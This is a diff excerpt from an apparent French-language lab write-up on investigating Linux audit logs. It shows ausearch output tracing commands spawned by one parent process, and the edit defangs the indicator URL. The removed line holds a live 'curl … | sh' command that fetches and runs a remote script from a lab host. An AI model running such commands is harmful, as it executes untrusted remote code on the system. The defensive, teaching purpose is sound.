@@ -147,7 +147,7 @@ type=SYSCALL msg=audit(08/25/25 16:28:11.727:982) : syscall=execve success=yes e
 ubuntu@thm-vm:~$ ausearch -i --ppid 3898 | grep 'proctitle'
 type=PROCTITLE msg=audit(08/25/25 16:28:17.101:983) : proctitle=/bin/sh -c whoami
 type=PROCTITLE msg=audit(08/25/25 16:28:18.230:985) : proctitle=/bin/sh -c ls -la
-type=PROCTITLE msg=audit(08/25/25 16:28:19.765:987) : proctitle=/bin/sh -c curl http://17gs9q1puh8o-bot.thm | sh
+type=PROCTITLE msg=audit(08/25/25 16:28:19.765:987) : proctitle=/bin/sh -c curl hxxp[://]17gs9q1puh8o-bot[.]thm | sh
 ```
 
 Ce que le parent révèle :
